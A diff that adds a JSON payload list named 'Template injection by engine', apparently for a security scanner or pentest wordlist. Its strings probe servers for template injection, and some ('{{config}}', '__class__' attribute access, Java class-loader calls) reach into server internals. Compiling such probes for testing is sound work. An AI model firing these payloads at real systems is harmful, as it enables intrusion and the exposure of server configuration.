@@ -1,0 +1,25 @@
+{
+  "name": "Template injection by engine",
+  "category": "ssti",
+  "purpose": "Evaluate an expression server-side to find the template engine in use.",
+  "values": [
+    "${7*7}",
+    "{{7*7}}",
+    "#{7*7}",
+    "{7*7}",
+    "<%= 7*7 %>",
+    "${{7*7}}",
+    "#{ 7*7 }",
+    "{{7*7}}${7*7}",
+    "{{ \"\"|attr(\"__class__\") }}",
+    "${T(java.lang.Math).PI}",
+    "*{7*7}",
+    "@(7*7)",
+    "{{config}}",
+    "${{<%[%'\"}}%\\",
+    "{%print(7*7)%}",
+    "{{7*\"7\"}}",
+    "[[${7*7}]]",
+    "${class.getClassLoader()}"
+  ]
+}
